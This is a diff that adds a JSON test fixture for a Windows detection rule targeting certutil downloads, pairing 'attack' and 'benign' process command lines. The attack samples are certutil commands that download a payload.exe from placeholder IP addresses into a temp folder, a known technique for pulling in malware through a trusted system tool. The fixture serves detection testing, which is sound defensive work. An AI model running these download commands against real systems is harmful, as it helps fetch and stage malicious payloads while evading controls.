@@ -1,0 +1,23 @@
+{
+  "rule": "proc_creation_win_certutil_download",
+  "attack": [
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.44/payload.exe C:\\Temp\\p.exe"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil -verifyctl -f http://203.0.113.8/cert.cer"
+    }
+  ],
+  "benign": [
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -hashfile C:\\Temp\\report.pdf SHA256"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl.exe -o update.zip https://192.0.2.60/update.zip"
+    }
+  ]
+}
